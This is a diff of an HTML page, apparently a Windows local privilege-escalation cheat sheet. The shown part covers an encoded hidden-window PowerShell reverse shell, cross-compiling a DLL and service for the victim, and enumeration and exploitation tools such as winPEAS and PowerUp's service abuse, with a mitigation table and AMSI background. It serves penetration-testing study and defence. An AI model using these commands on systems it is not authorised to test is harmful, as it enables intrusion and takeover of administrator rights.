 <p class="k k-note"><strong>Explanation:</strong> The script generates a PowerShell reverse shell (a TCPClient reads commands from the connection, runs them with <code>iex</code> and returns the result) and encodes it as <strong>Base64 of UTF-16LE</strong>, because <code>powershell -e</code> (EncodedCommand) requires exactly that encoding. <code>-nop</code> no profile, <code>-w hidden</code> no window. (<code>encode(&#39;utf16&#39;)[2:]</code> was simplified to <code>encode(&#39;utf-16-le&#39;)</code>: the same result without removing the BOM by hand.)</p>
-<h2 id="Windows-Local-PrivEsc-s150"><span class="num">19.</span> Cross Compilation <a class="anchor" href="#Windows-Local-PrivEsc-s150" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s151"><span class="num">19.</span> Cross Compilation <a class="anchor" href="#Windows-Local-PrivEsc-s151" aria-label="Link to this section">#</a></h2>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>sudo apt install mingw-w64             <span class="c"> # <bdi dir="ltr">Debian / Kali / Ubuntu</bdi></span>
 sudo pacman -S mingw-w64-gcc           <span class="c"> # <bdi dir="ltr">Arch</bdi></span>
 
@@ -1595,20 +1650,20 @@ i686-w64-mingw32-gcc hello.c -static -o hello32.exe                             
 x86_64-w64-mingw32-gcc -shared -o evil.dll evil.c                                    <span class="c"> # <bdi dir="ltr">DLL</bdi></span>
 x86_64-w64-mingw32-gcc -mwindows -municode -O2 -s -o simpleService.exe simpleService.c  <span class="c"> # <bdi dir="ltr">Windows service</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> You compile a Windows exe / DLL from a Linux machine. <code>-static</code> bundles the libraries into the file so it needs no DLLs on the victim. <code>-mwindows</code> no console window, <code>-municode</code> uses <code>wmain</code> (Unicode), <code>-s</code> strips the symbols.</p>
-<h2 id="Windows-Local-PrivEsc-s151"><span class="num">20.</span> Enumeration Scripts <a class="anchor" href="#Windows-Local-PrivEsc-s151" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s152">winPEAS <a class="anchor" href="#Windows-Local-PrivEsc-s152" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s152"><span class="num">20.</span> Enumeration Scripts <a class="anchor" href="#Windows-Local-PrivEsc-s152" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s153">winPEAS <a class="anchor" href="#Windows-Local-PrivEsc-s153" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS"><svg aria-hidden="true"><use href="#i-git"/></svg>peass-ng/PEASS-ng</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\winPEASx64.exe                     <span class="c"> # <bdi dir="ltr">all checks</bdi></span>
 .\winPEASx64.exe quiet servicesinfo  <span class="c"> # <bdi dir="ltr">services only</bdi></span>
 .\winPEASx64.exe log                 <span class="c"> # <bdi dir="ltr">saves to out.txt</bdi></span>
 . .\winPEAS.ps1                      <span class="c"> # <bdi dir="ltr">the PowerShell version (winPEAS/winPEASps1/winPEAS.ps1)</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> The most complete tool: it checks every technique in this note and colors the results (<span class="sig high" role="img" aria-label="Loud"></span> red/yellow = very likely). The <code>.ps1</code> version is useful if the exe is caught.</p>
-<h3 id="Windows-Local-PrivEsc-s153">PrivescCheck <a class="anchor" href="#Windows-Local-PrivEsc-s153" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s154">PrivescCheck <a class="anchor" href="#Windows-Local-PrivEsc-s154" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/PrivescCheck"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/PrivescCheck</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>powershell -ep bypass -c &quot;. .\PrivescCheck.ps1; Invoke-PrivescCheck&quot;
 powershell -ep bypass -c &quot;. .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended -Report PrivescCheck_$($env:COMPUTERNAME) -Format TXT,HTML&quot;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> A clean, accurate PowerShell script (fewer false positives than winPEAS). <code>-Extended</code> extra checks, <code>-Report</code> saves a report. <code>-ep bypass</code> bypasses the Execution Policy (not a security control, just a setting).</p>
-<h3 id="Windows-Local-PrivEsc-s154">PowerUp <a class="anchor" href="#Windows-Local-PrivEsc-s154" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s155">PowerUp <a class="anchor" href="#Windows-Local-PrivEsc-s155" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>. .\PowerUp.ps1
 Invoke-AllChecks                    <span class="c"> # <bdi dir="ltr">or Invoke-PrivescAudit -HTMLReport</bdi></span>
@@ -1617,26 +1672,26 @@ Get-UnquotedService                 <span class="c"> # <bdi dir="ltr">unquoted p
 Get-ModifiableServiceFile           <span class="c"> # <bdi dir="ltr">writable binaries</bdi></span>
 Invoke-ServiceAbuse -Name &lt;SERVICE&gt; -UserName &lt;USER&gt;  <span class="c"> # <bdi dir="ltr">exploitation: adds the user to Administrators</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Checks + <strong>exploitation</strong> in one tool. Old and known to Defender.</p>
-<h3 id="Windows-Local-PrivEsc-s155">SharpUp / Seatbelt <a class="anchor" href="#Windows-Local-PrivEsc-s155" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s156">SharpUp / Seatbelt <a class="anchor" href="#Windows-Local-PrivEsc-s156" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SharpUp"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SharpUp</a>
 <a class="tool" dir="ltr" href="https://github.com/GhostPack/Seatbelt"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Seatbelt</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\SharpUp.exe audit
 .\Seatbelt.exe -group=all
 .\Seatbelt.exe -group=user</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <strong>SharpUp</strong> = PowerUp written in C#. <strong>Seatbelt</strong> is a situational awareness tool: it collects a lot of information about the machine (credentials, security settings, history, tokens) without exploiting anything.</p>
-<h3 id="Windows-Local-PrivEsc-s156">BeRoot <a class="anchor" href="#Windows-Local-PrivEsc-s156" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s157">BeRoot <a class="anchor" href="#Windows-Local-PrivEsc-s157" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/AlessandroZ/BeRoot"><svg aria-hidden="true"><use href="#i-git"/></svg>AlessandroZ/BeRoot</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\beRoot.exe</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It checks the common misconfigurations (services, AlwaysInstallElevated, tasks, writable PATH folders).</p>
-<h3 id="Windows-Local-PrivEsc-s157">Privesc (enjoiz) <a class="anchor" href="#Windows-Local-PrivEsc-s157" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s158">Privesc (enjoiz) <a class="anchor" href="#Windows-Local-PrivEsc-s158" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/enjoiz/Privesc"><svg aria-hidden="true"><use href="#i-git"/></svg>enjoiz/Privesc</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>. .\privesc.ps1</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> A simple PowerShell script that looks for misconfigurations leading to privesc.</p>
-<h3 id="Windows-Local-PrivEsc-s158">PrivKit (Cobalt Strike BOF) <a class="anchor" href="#Windows-Local-PrivEsc-s158" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s159">PrivKit (Cobalt Strike BOF) <a class="anchor" href="#Windows-Local-PrivEsc-s159" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/merterpreter/PrivKit"><svg aria-hidden="true"><use href="#i-git"/></svg>merterpreter/PrivKit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>beacon&gt; privcheck</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> A <strong>Beacon Object File</strong> that runs inside the beacon itself (no new process and no PowerShell) and checks: unquoted paths, AlwaysInstallElevated, autologon, credential manager, privileges, and modifiable services and tasks.</p>
-<h2 id="Windows-Local-PrivEsc-s159">Mitigation (protection against each technique) <a class="anchor" href="#Windows-Local-PrivEsc-s159" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s160">Mitigation (protection against each technique) <a class="anchor" href="#Windows-Local-PrivEsc-s160" aria-label="Link to this section">#</a></h2>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>Technique</th>
 <th>Protection</th>
@@ -1718,14 +1773,14 @@ Invoke-ServiceAbuse -Name &lt;SERVICE&gt; -UserName &lt;USER&gt;  <span class="c
 <td>The latest Defender engine updates, Tamper Protection, ASR in Block, WDAC, monitoring of <code>phoneinfo.dll</code> and QueueReporting</td>
 </tr>
 </tbody></table></div>
-<h2 id="Windows-Local-PrivEsc-s160"><span class="num">21.</span> AMSI (for reference) <a class="anchor" href="#Windows-Local-PrivEsc-s160" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s161"><span class="num">21.</span> AMSI (for reference) <a class="anchor" href="#Windows-Local-PrivEsc-s161" aria-label="Link to this section">#</a></h2>
 <p class="k k-note"><strong>The idea:</strong> <strong>AMSI</strong> (Antimalware Scan Interface) is an interface that makes PowerShell, .NET, VBScript and JScript send any code to the antivirus for scanning <strong>before it runs</strong>, even if the code is loaded in memory or obfuscated. That is why PowerUp and PowerView are caught even when you load them with <code>iex</code>.</p>
 <p class="k k-note"><strong>How it works:</strong> PowerShell calls <code>AmsiScanBuffer()</code> from <code>amsi.dll</code> before running any script block, and the AV answers clean or malicious.</p>
 <p class="k k-note"><strong>The bypasses all rely on one idea:</strong> making the process think AMSI is not working, or corrupting the scan result inside the process itself. But <strong>Defender now detects most well-known public bypasses by signature</strong>, and the scan itself may be logged.</p>
 <blockquote>
 <p class="k k-tip">The code was removed from this note.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s161">References <a class="anchor" href="#Windows-Local-PrivEsc-s161" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s162">References <a class="anchor" href="#Windows-Local-PrivEsc-s162" aria-label="Link to this section">#</a></h2>
 <ul>
 <li><a href="https://jlajara.gitlab.io/Potatoes_Windows_Privesc">Potatoes – Windows Privilege Escalation (Jorge Lajara)</a>: source of the Potatoes drawings</li>
 <li><a href="https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/">PrintSpoofer – Abusing Impersonation Privileges (itm4n)</a></li>
